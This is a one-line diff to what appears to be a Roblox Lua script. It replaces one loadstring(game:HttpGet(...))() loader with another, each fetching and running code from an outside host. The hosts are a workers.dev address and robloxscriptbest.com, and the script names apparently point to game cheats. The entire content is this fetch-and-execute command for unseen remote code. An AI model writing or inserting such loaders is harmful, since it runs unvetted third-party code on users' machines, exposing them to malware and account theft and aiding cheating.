@@ -1,1 +1,1 @@
-loadstring(game:HttpGet("https://dynexprotector.vawnhat18th6.workers.dev/raw/kaitunbf"))()
+loadstring(game:HttpGet("https://robloxscriptbest.com/script/loader.php?script=chilliv5"))()
